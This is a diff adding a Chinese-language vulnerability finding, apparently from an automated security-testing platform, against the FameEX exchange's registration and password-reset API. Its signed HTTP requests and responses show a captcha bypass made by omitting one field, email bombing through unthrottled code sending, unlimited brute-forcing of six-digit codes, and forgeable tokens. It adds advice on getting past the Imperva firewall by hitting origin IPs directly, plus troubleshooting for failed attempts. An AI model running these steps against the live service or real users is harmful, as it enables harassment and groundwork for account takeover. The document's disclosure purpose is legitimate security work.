@@ -1,0 +1,105 @@
+# FameEX /fe-ex-api 注册/重置链：省略 verificationType 即跳过 Geetest + 发码无全局限速 + 6 位码无尝试上限 + 注册 token 可伪造
+
+## 0. 一句话判据
+同一 payload，body 里**带** `verificationType:"2"` → `10003110 Sliding verification failed`；
+**删掉该字段** → 直接 `code 0` 并签发重置/注册 token，且邮件验证码已被触发。
+下游 `emailValidCode` 只按**单邮箱 60s 冷却**、无全局/IP 维度限速；
+`reg_email_confirm` 对同一 token 连打 121 次随机 6 位码全部 `10022`、无 429/无锁定/无会话绑定；
+`register_pc_<任意邮箱>` 形式的 token 可直接伪造并被确认接口接受。
+
+## 1. 前置条件
+- 无需账号；需能算 `X-Time` / `X-Sign`（只签参数名，app_key 从官方 APK / 前端 bundle 静态提取）。
+- 敏感字段：`base64(AES-128-ECB(PKCS7, key))("<值>|<毫秒>")`。
+- 头：`Origin: https://www.fameex.com`、`Exchange-Client: pc`、`Content-Type: application/json`。
+- 若 Imperva 边缘受限，可用 `--resolve` 直连源站（如 35.201.186.92 / 35.198.253.77，SNI/Host 仍写 webapi.fameex.com），并 `--noproxy '*'`。
+
+## 2. 基线（Geetest 生效）
+```http
+POST /fe-ex-api/v4/user/reset_password_step_one HTTP/2
+Host: webapi.fameex.com
+Content-Type: application/json
+Origin: https://www.fameex.com
+Exchange-Client: pc
+X-Time: <ms>
+X-Sign: <md5("X-Time=<ms>&email&token&verificationType&app_key=<APP_KEY>")>
+
+{"token":true,"email":"<AES(<known-registered-email>|<ms>)>","verificationType":"2"}
+```
+```json
+HTTP/2 200
+{"code":"10003110","msg":"Sliding verification failed"}
+```
+
+## 3. 降级：删掉 verificationType
+同一 body 只删除 `verificationType` 字段（签名参数表同步去掉该名字）：
+```json
+HTTP/2 200
+{"code":"0","msg":"Succeed","data":{"isGoogleAuth":"0","token":"<重置令牌>"}}
+```
+对**真实已注册账号**同样签发 token，且邮件验证码已发出。
+手机侧同理：`POST /fe-ex-api/v1/user/reg_mobile_chk_info` 带 `verificationType:"2"` → 10003110；省略 → `{"code":"0","data":{"token":"register_pc_<mobile>"}}`。
+
+## 4. 发码接口：只有单邮箱 60s 冷却，没有全局限速
+```http
+POST /fe-ex-api/v1/user/reg_email_chk_info
+{"email":"<AES(random@example.com)>","token":true}
+→ 200 {"code":"0","data":{"token":"register_pc_<email>"}}
+
+POST /fe-ex-api/v4/common/emailValidCode
+{"operationType":"1","token":"register_pc_<email>"}
+→ 200 {"code":"0","msg":"Succeed"}
+```
+- 同一邮箱立即重发 → `{"code":"211002","data":{"remainingDisabledSeconds":56}}`（按邮箱 60s 冷却）。
+- **8 个不同邮箱在 ~11s 内全部 code 0** → 无全局/IP 维度限速，可对任意数量邮箱批量发信（邮件轰炸）。
+- 发码接口即使 body 带 `verificationType:"2"` 也直接 code 0（不校验滑块）。
+
+## 5. 验证码校验：无次数上限、无锁定、无 token 绑定
+```http
+POST /fe-ex-api/v1/user/reg_email_confirm
+{"token":"register_pc_<email>","emailCode":"<随机6位>"}
+```
+实测：20 次间隔 2s + 40 次连续（2.7 req/s）+ 60 次 10 线程并发（**19.3 req/s**）
+= **121/121 全 `{"code":"10022","msg":"Verification code failed"}`**，无 429/211002，token 之后仍有效。
+
+## 6. token 可伪造
+```json
+POST /fe-ex-api/v1/user/reg_email_confirm
+{"token":"register_pc_support@fameex.com","emailCode":"123456"}
+→ 200 {"code":"10022","msg":"Verification code failed"}
+```
+返回的是「验证码错」而不是「token 无效」→ 确认接口接受任意按规则拼出的 token，验证者无需先请求发码即可对任意邮箱提交猜测。
+但 `set_email_password` 用伪造 token → `160002`，即无法只靠伪造 token 直接落密码。
+
+## 7. 下游重置链同样无锁定
+- `step_two_a`：36 次随机 `emailCode` 全部 10022，无锁定；
+- `step_two_b`：5 次随机 `googleCode` 全部 10010（`isGoogleAuth=0` 仍进入 Google 校验分支）；
+- `step_three`：仅用伪造 token 测试 → 10021（未做真实改密）。
+
+## 8. 判据汇总
+| 观测 | 结论 |
+|---|---|
+| 带 verificationType → 10003110 | Geetest 闸门确实存在 |
+| 删字段 → code 0 + token | 闸门可按字段省略绕过 |
+| 8 个邮箱 11s 内 8/8 成功 | 发码只按邮箱冷却，无全局/IP 限速 |
+| 同一 token 121 次随机码全 10022 | 6 位码可被持续在线枚举，无锁定 |
+| 伪造 register_pc_<email> → 10022 而非 token 无效 | token 可预测/可伪造 |
+
+## 9. 影响与边界
+- 现实影响：邮件轰炸（可对任意邮箱批量投递）+ 注册/密码重置验证码的持续在线凭据强度验证（19.3 req/s），是账号接管的前置条件。
+- 未闭环：本次**没有**真正改密或接管任何账号；`set_email_password` 用伪造 token 被 160002 拒绝。
+- 只对自控邮箱做批量发码；对真实用户邮箱发码属骚扰，注意授权边界。
+
+## 10. 失败时的常见原因
+- 恒 10003110：body 里残留 `verificationType`（连空串也算）。
+- 401/签名错误：X-Sign 参数名列表与 body 实际键不一致（删了字段却没改签名）。
+- 403 nginx HTML：伪造 `X-Forwarded-For` / `X-Real-IP` 头会被源站 nginx 直接拒。
+- 211002：同一邮箱 60s 内重发，等剩余秒数。
+- 被 Imperva 拦：串行、复用 incap_ses、或 `--resolve` 打源站。
+
+## 11. 与同产品其它条目的关系
+- 登录/注册发码的**根路径**缺失 Geetest 见 id 15013；OAuth 链的 verificationType 省略见 id 15010；找回密码的 appapi 根路径签发 token 见 id 15046（本条覆盖的是 **fe-ex-api（Web/版本化）侧的注册/重置链**与发码/验码节流缺口）。
+- 三条根因相同（验证码策略未在服务端统一装配），端点与影响面不同，按需组合使用。
+
+## 12. 溯源
+- task#14 / finding_id=162（verdict=verified，status=confirmed）。
+- 2026-11-18 于平台 Linux 执行环境用 python3 + requests（socket 钉源站 35.201.186.92，绕过 Imperva）实测；脚本与原始响应 `/opt/artex/data/tasks/14/i2473/p2473.py`、`results.jsonl`。
